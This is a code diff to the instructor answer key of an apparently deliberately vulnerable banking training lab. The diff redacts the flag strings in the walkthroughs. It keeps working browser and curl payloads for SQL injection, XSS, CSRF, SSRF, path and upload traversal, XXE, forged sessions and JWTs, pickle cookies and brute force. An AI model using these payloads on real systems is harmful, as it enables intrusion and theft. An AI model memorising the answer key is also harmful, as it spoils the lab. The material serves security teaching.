@@ -640,7 +640,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/login\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"username=admin' --&password=123\"}).then(()=>console.log(\"Cookies:\", document.cookie));",
         "command": "curl -i -c cookies.txt -X POST \"{BANK}/login\" -d \"username=admin' --&password=123\"",
-        "walkthrough": "The login SQL query concatenates username directly without parameters: SELECT * FROM users WHERE username='admin' --' AND password_hash='...'. The `--` turns the password check into a comment and returns the admin row; seeing the password hash mismatch, the server records FLAG{r0ck_sqli_auth_bypass_91a} in the x_audit_note cookie.",
+        "walkthrough": "The login SQL query concatenates username directly without parameters: SELECT * FROM users WHERE username='admin' --' AND password_hash='...'. The `--` turns the password check into a comment and returns the admin row; seeing the password hash mismatch, the server records the flag in cookie `x_audit_note`.",
         "flag": FLAGS["sql_injection"],
     },
     "idor": {
@@ -652,7 +652,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/accounts/1\").then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt \"{BANK}/accounts/1\"",
-        "walkthrough": "GET /accounts/<id> checks only that you are signed in, never checking `AND user_id = current_user.id`. Changing the numeric ID reveals another user's private balance and FLAG{r0ck_idor_account_view_2b4}.",
+        "walkthrough": "GET /accounts/<id> checks only that you are signed in, never checking `AND user_id = current_user.id`. Changing the numeric ID reveals another user's private balance and prints FLAG{...} in the compliance note.",
         "flag": FLAGS["idor"],
     },
     "broken_access_control": {
@@ -664,7 +664,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/admin/audit-log\").then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "curl -s \"{BANK}/admin/audit-log\"",
-        "walkthrough": "The main `/admin` page checks `role == 'admin'`, but developers forgot to add that check on `/admin/audit-log`. Visiting it directly leaks all user credentials and FLAG{r0ck_missing_authz_check_7c1}.",
+        "walkthrough": "The main `/admin` page checks `role == 'admin'`, but developers forgot to add that check on `/admin/audit-log`. Visiting it directly leaks all user credentials and prints FLAG{...} at the bottom.",
         "flag": FLAGS["broken_access_control"],
     },
     "privilege_escalation": {
@@ -676,7 +676,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/onboard/a91f7e2c\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"username=esc_\"+Date.now()+\"&password=Pass@1234&role=admin\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "curl -s -X POST \"{BANK}/onboard/a91f7e2c\" -d \"username=newadmin99&password=Pass@1234&role=admin\"",
-        "walkthrough": "The invite token belongs to `intended_role = 'support'`, but POST /onboard/<token> blindly trusts `request.form['role']` from the client browser instead of ignoring the hidden field, printing FLAG{r0ck_onboard_role_trust_d93}.",
+        "walkthrough": "The invite token belongs to `intended_role = 'support'`, but POST /onboard/<token> blindly trusts `request.form['role']` from the client browser instead of ignoring the hidden field, printing FLAG{...} on success.",
         "flag": FLAGS["privilege_escalation"],
     },
     "stored_xss": {
@@ -688,7 +688,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "(async()=>{const f=(u,b)=>fetch(\"{BANK_PATH}\"+u,{method:\"POST\",headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"},body:b});await f(\"/login\",\"username=arjun.mehta&password=Password@123\");await f(\"/support\",\"subject=Help&body=%3Cscript%3Ealert(1)%3C/script%3E\");await f(\"/login\",\"username=admin&password=Adm1n@2024\");const h=await fetch(\"{BANK_PATH}/admin\").then(r=>r.text());console.log((h.match(/FLAG\\{[^}]+\\}/)||[])[0]);})();",
         "command": "curl -s -c b.txt -b b.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b b.txt -X POST \"{BANK}/support\" -d \"subject=Help&body=<script>alert(1)</script>\" && curl -s -c b.txt -b b.txt -X POST \"{BANK}/login\" -d \"username=admin&password=Adm1n@2024\" && curl -s -b b.txt \"{BANK}/admin\"",
-        "walkthrough": "Ticket bodies are saved unescaped and rendered with Jinja's `|safe`. When an administrator views `/admin`, the stored `<script>` executes in admin context and reveals FLAG{r0ck_stored_xss_ticket_55e}.",
+        "walkthrough": "Ticket bodies are saved unescaped and rendered with Jinja's `|safe`. When an administrator views `/admin`, the stored `<script>` executes in admin context and reveals FLAG{...}.",
         "flag": FLAGS["stored_xss"],
     },
     "reflected_xss": {
@@ -699,7 +699,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/transactions?q=%3Cscript%3Ealert(1)%3C/script%3E\").then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt \"{BANK}/transactions?q=%3Cscript%3Ealert(1)%3C/script%3E\"",
-        "walkthrough": "`GET /transactions?q=...` wraps your raw search string inside `Markup()` without HTML escaping, reflecting `<script>` tags into the response along with HTML comment `<!-- FLAG{r0ck_reflected_xss_search_f12} -->`.",
+        "walkthrough": "`GET /transactions?q=...` wraps your raw search string inside `Markup()` without HTML escaping, reflecting `<script>` tags into the response along with an HTML comment containing FLAG{...}.",
         "flag": FLAGS["reflected_xss"],
     },
     "csrf": {
@@ -711,7 +711,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/transfers\", {method:\"POST\", referrerPolicy:\"no-referrer\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"to_account_number=XXXX-XXXX-7788&amount=5\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/transfers\" -d \"to_account_number=XXXX-XXXX-7788&amount=5\"",
-        "walkthrough": "Because `/transfers` validates neither a CSRF token nor a same-origin `Referer` header, any cross-origin POST completes the fund transfer using the victim's cookies and returns FLAG{r0ck_csrf_transfer_no_token_6a8}.",
+        "walkthrough": "Because `/transfers` validates neither a CSRF token nor a same-origin `Referer` header, any cross-origin POST completes the fund transfer using the victim's cookies and returns FLAG{...} in the confirmation banner.",
         "flag": FLAGS["csrf"],
     },
     "ssrf": {
@@ -723,7 +723,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/loans\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"bureau_url=http://127.0.0.1:5000/internal/credit-feed\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/loans\" -d \"bureau_url=http://127.0.0.1:5000/internal/credit-feed\"",
-        "walkthrough": "`POST /loans` fetches the user-supplied `bureau_url` server-side without blocking loopback (`127.0.0.1` / `localhost`), exposing the internal `/internal/credit-feed` service and FLAG{r0ck_ssrf_credit_bureau_3d7}.",
+        "walkthrough": "`POST /loans` fetches the user-supplied `bureau_url` server-side without blocking loopback (`127.0.0.1` / `localhost`), exposing the internal `/internal/credit-feed` service and FLAG{...}.",
         "flag": FLAGS["ssrf"],
     },
     "path_traversal": {
@@ -735,7 +735,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/statements/download?file=../secrets_store/statement_archive.txt\").then(r=>r.text()).then(t=>console.log(t));",
         "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt \"{BANK}/statements/download?file=../secrets_store/statement_archive.txt\"",
-        "walkthrough": "`/statements/download` joins user input directly onto `statements/` without checking canonical containment (`../`), letting you read `secrets_store/statement_archive.txt` containing FLAG{r0ck_path_traversal_statement_c40}.",
+        "walkthrough": "`/statements/download` joins user input directly onto `statements/` without checking canonical containment (`../`), letting you read `secrets_store/statement_archive.txt` containing FLAG{...}.",
         "flag": FLAGS["path_traversal"],
     },
     "weak_auth": {
@@ -746,7 +746,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/legacy/users-export\").then(r=>r.text()).then(t=>console.log(t));",
         "command": "curl -s \"{BANK}/robots.txt\" && curl -s \"{BANK}/legacy/users-export\"",
-        "walkthrough": "Sensitive internal paths listed in `robots.txt` are publicly readable. Fetching `/legacy/users-export` exposes unsalted 32-char MD5 hashes alongside `# FLAG{r0ck_unsalted_md5_hashes_9e2}`.",
+        "walkthrough": "Sensitive internal paths listed in `robots.txt` are publicly readable. Fetching `/legacy/users-export` exposes unsalted 32-char MD5 hashes alongside FLAG{...} at the end of the file.",
         "flag": FLAGS["weak_auth"],
     },
     "session_mgmt": {
@@ -757,7 +757,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "document.cookie=\"session=\"+btoa(\"admin:admin\")+\"; path={BANK_PATH or '/'}\"; location.href=\"{BANK_PATH}/admin\";",
         "command": "curl -s -b \"session=YWRtaW46YWRtaW4=\" \"{BANK}/admin\"",
-        "walkthrough": "Because the `session` cookie has no HMAC/Cryptographic signature, encoding `admin:admin` to Base64 (`YWRtaW46YWRtaW4=`) lets anyone impersonate admin on `/admin` and collect FLAG{r0ck_forgeable_session_b61}.",
+        "walkthrough": "Because the `session` cookie has no HMAC/Cryptographic signature, encoding `admin:admin` to Base64 (`YWRtaW46YWRtaW4=`) lets anyone impersonate admin on `/admin` and collect the `Session audit` flag.",
         "flag": FLAGS["session_mgmt"],
     },
     "jwt_weakness": {
@@ -768,7 +768,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "const b=o=>btoa(JSON.stringify(o)).replace(/=+$/,\"\").replace(/\\+/g,\"-\").replace(/\\//g,\"_\"); fetch(\"{BANK_PATH}/api/mobile/me\",{headers:{Authorization:\"Bearer \"+b({alg:\"none\",typ:\"JWT\"})+\".\"+b({username:\"admin\",role:\"admin\"})+\".\"}}).then(r=>r.json()).then(d=>console.log(d));",
         "command": "curl -s -H \"Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6ImFkbWluIiwicm9sZSI6ImFkbWluIn0.\" \"{BANK}/api/mobile/me\"",
-        "walkthrough": "Accepting `alg: none` skips signature verification completely (and `rb_m0bile_2024` is crackable via dictionary attack). Forging `role: admin` returns `vault: FLAG{r0ck_jwt_weak_secret_alg_none_1f8}`.",
+        "walkthrough": "Accepting `alg: none` skips signature verification completely (and `rb_m0bile_2024` is crackable via dictionary attack). Forging `role: admin` unlocks the JSON `vault` field containing FLAG{...}.",
         "flag": FLAGS["jwt_weakness"],
     },
     "mass_assignment": {
@@ -779,7 +779,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/profile\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"display_name=Arjun&bio=upgraded&is_premium=1&daily_limit=999999\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/profile\" -d \"display_name=Arjun&bio=hi&is_premium=1&daily_limit=999999\" && curl -s -b c.txt \"{BANK}/profile\"",
-        "walkthrough": "`POST /profile` (and `/register`) binds client-submitted hidden fields `is_premium` and `daily_limit` straight to SQLite without an allow-list, elevating privileges and displaying FLAG{r0ck_mass_assign_premium_77d}.",
+        "walkthrough": "`POST /profile` (and `/register`) binds client-submitted hidden fields `is_premium` and `daily_limit` straight to SQLite without an allow-list, elevating privileges and displaying FLAG{...} on `/profile`.",
         "flag": FLAGS["mass_assignment"],
     },
     "insecure_upload": {
@@ -790,7 +790,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "const fd=new FormData(); fd.append(\"proof\", new Blob([\"evidence\"],{type:\"text/plain\"}), \"../escaped.txt\"); fetch(\"{BANK_PATH}/cards\",{method:\"POST\",body:fd}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "echo proof > sample.txt && curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -F \"proof=@sample.txt;filename=../escaped.txt\" \"{BANK}/cards\"",
-        "walkthrough": "`POST /cards` accepts `f.filename` verbatim without sanitizing via `secure_filename()` / `os.path.basename()`, allowing path traversal filenames like `../escaped.txt` and returning FLAG{r0ck_upload_traversal_dispute_a05}.",
+        "walkthrough": "`POST /cards` accepts `f.filename` verbatim without sanitizing via `secure_filename()` / `os.path.basename()`, allowing path traversal filenames like `../escaped.txt` and returning FLAG{...}.",
         "flag": FLAGS["insecure_upload"],
     },
     "race_condition": {
@@ -802,7 +802,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "await Promise.all([fetch(\"{BANK_PATH}/redeem-cashback\",{method:\"POST\"}), fetch(\"{BANK_PATH}/redeem-cashback\",{method:\"POST\"})]); console.log(\"Cookies:\", document.cookie);",
         "command": "curl -s -c c.txt -X POST \"{BANK}/register\" -d \"username=racer88&password=Pass@1234\" && curl -s -c c.txt -b c.txt -X POST \"{BANK}/login\" -d \"username=racer88&password=Pass@1234\" && python -c \"import concurrent.futures, subprocess; concurrent.futures.ThreadPoolExecutor().map(lambda _: subprocess.run(['curl','-s','-i','-b','c.txt','-X','POST','{BANK}/redeem-cashback']), [1,2])\"",
-        "walkthrough": "Between checking `SELECT 1 FROM redeemed` and inserting the row, `time.sleep(0.4)` creates a Time-Of-Check to Time-Of-Use (TOCTOU) window. Parallel POSTs double-credit ₹100 and set cookie `x_audit_note=FLAG{r0ck_race_cashback_double_9b3}`.",
+        "walkthrough": "Between checking `SELECT 1 FROM redeemed` and inserting the row, `time.sleep(0.4)` creates a Time-Of-Check to Time-Of-Use (TOCTOU) window. Parallel POSTs double-credit ₹100 and set FLAG{...} in cookie `x_audit_note`.",
         "flag": FLAGS["race_condition"],
     },
     "rate_limiting": {
@@ -813,7 +813,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "for(let i=1;i<=11;i++){const h=await fetch(\"{BANK_PATH}/login\",{method:\"POST\",headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"},body:\"username=arjun.mehta&password=wrong\"+i}).then(r=>r.text());const m=h.match(/FLAG\\{[^}]+\\}/);if(m){console.log(m[0]);break;}}",
         "command": "python -c \"import urllib.request, urllib.parse, re; [print(re.findall(r'FLAG\\{[^}]+\\}', urllib.request.urlopen('{BANK}/login', urllib.parse.urlencode({'username':'arjun.mehta','password':f'bad{i}'}).encode()).read().decode())) for i in range(11)]\"",
-        "walkthrough": "`POST /login` counts failed attempts only for scoring — it never rate-limits, adds delays, or locks out brute-force traffic, printing FLAG{r0ck_no_throttle_brute_force_e61} once 10 failures occur within 60 seconds.",
+        "walkthrough": "`POST /login` counts failed attempts only for scoring — it never rate-limits, adds delays, or locks out brute-force traffic, printing FLAG{...} in the error banner once 10 failures occur within 60 seconds.",
         "flag": FLAGS["rate_limiting"],
     },
     "open_redirect": {
@@ -825,7 +825,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "// Browsers hide headers on cross-origin 302 redirects from fetch(). Use DevTools Network -> tick 'Preserve log' -> log in at {BANK_PATH}/login?next=https://evil.example.com -> check 302 Response Header 'X-Redirect-Audit' (or run the curl command below).",
         "command": "curl -i -X POST \"{BANK}/login?next=https://evil.example.com\" -d \"username=arjun.mehta&password=Password@123\"",
-        "walkthrough": "`/login` passes the `?next=` parameter directly to `redirect(dest)` without verifying same-host ownership, issuing a `302` off-site redirect carrying header `X-Redirect-Audit: FLAG{r0ck_open_redirect_next_param_44c}`.",
+        "walkthrough": "`/login` passes the `?next=` parameter directly to `redirect(dest)` without verifying same-host ownership, issuing a `302` off-site redirect carrying header `X-Redirect-Audit` with FLAG{...}.",
         "flag": FLAGS["open_redirect"],
     },
     "xxe": {
@@ -837,7 +837,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/statements/import\",{method:\"POST\",headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"},body:\"xml=\"+encodeURIComponent('<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///secrets_store/xxe_only.txt\">]><foo>&xxe;</foo>')}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/statements/import\" --data-urlencode \"xml=<!DOCTYPE foo [<!ENTITY xxe SYSTEM 'file:///secrets_store/xxe_only.txt'>]><foo>&xxe;</foo>\"",
-        "walkthrough": "`/statements/import` parses XML with `lxml.etree.XMLParser(resolve_entities=True)`, allowing DOCTYPE external entities to read `secrets_store/xxe_only.txt` and output FLAG{r0ck_xxe_statement_import_7aa}.",
+        "walkthrough": "`/statements/import` parses XML with `lxml.etree.XMLParser(resolve_entities=True)`, allowing DOCTYPE external entities to read `secrets_store/xxe_only.txt` and display FLAG{...}.",
         "flag": FLAGS["xxe"],
     },
     "insecure_deserialization": {
@@ -848,7 +848,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "document.cookie=\"notif_prefs=gAWVCQAAAAAAAACMBXB3bmVklC4=; path={BANK_PATH or '/'}\"; location.reload();",
         "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -b \"notif_prefs=gAWVCQAAAAAAAACMBXB3bmVklC4=\" \"{BANK}/notifications\"",
-        "walkthrough": "`/notifications` deserializes cookie `notif_prefs` with Python `pickle` without signature checks or JSON schema enforcement. Sending a tampered pickle payload (`gAWVCQAAAAAAAACMBXB3bmVklC4=`) triggers detection and prints FLAG{r0ck_pickle_notif_prefs_rce_2d9}.",
+        "walkthrough": "`/notifications` deserializes cookie `notif_prefs` with Python `pickle` without signature checks or JSON schema enforcement. Sending a tampered pickle payload (`gAWVCQAAAAAAAACMBXB3bmVklC4=`) triggers detection and prints FLAG{...}.",
         "flag": FLAGS["insecure_deserialization"],
     },
     "business_logic_info_exposure": {
@@ -860,7 +860,7 @@ INSTRUCTOR_SOLUTIONS = {
         ),
         "console_script": "fetch(\"{BANK_PATH}/transfers\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"to_account_number=XXXX-XXXX-7788&amount=-50\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
         "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/transfers\" -d \"to_account_number=XXXX-XXXX-7788&amount=-50\"",
-        "walkthrough": "`POST /transfers` checks `amount > balance` but never enforces `amount > 0`. Subtracting `-50` from your account credits your own balance while debiting Neha Kapoor, displaying FLAG{r0ck_negative_transfer_and_backup_leak_5f0}.",
+        "walkthrough": "`POST /transfers` checks `amount > balance` but never enforces `amount > 0`. Subtracting `-50` from your account credits your own balance while debiting Neha Kapoor, displaying FLAG{...}.",
         "flag": FLAGS["business_logic_info_exposure"],
     },
 }
